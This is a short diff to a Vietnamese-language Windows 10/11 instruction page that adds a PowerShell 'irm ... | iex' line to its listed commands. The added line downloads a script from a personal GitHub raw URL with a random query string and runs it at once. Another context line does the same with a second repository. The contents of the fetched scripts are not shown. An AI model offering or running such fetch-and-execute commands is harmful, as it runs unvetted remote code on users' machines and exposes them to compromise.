@@ -3,6 +3,12 @@ Tài liệu hướng dẫn
  Windows 10 / 11
 
 1. Lệnh sử dụng
+2. ```powershell
+irm "https://raw.githubusercontent.com/anhduytan2000-netizen/kiemtra.ps1/main/lenh?$(Get-Random)" | iex
+```
+
+---
+
 irm https://raw.githubusercontent.com/anhduytan2000-netizen/tai-app-khong-co-trinh-duyet/main/dowloadapp | iex
 Giải thích:
 
